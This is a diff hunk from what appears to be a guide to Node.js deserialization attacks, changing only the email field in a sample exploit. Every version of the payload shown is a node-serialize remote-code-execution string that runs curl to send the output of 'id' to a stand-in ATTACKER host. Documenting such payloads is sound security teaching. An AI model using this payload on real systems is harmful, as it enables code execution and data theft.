@@ -227,7 +227,7 @@ var payload = '{"rce":"_$$ND_FUNC$$_function(){require(\'child_process\').exec(\
 // When unserialize() processes this, it executes the function
 
 // Full HTTP exploit (in cookie or body):
-{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"<EMAIL-REDACTED>"}
+{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"test@test.com"}
 ```
 
 ### funcster
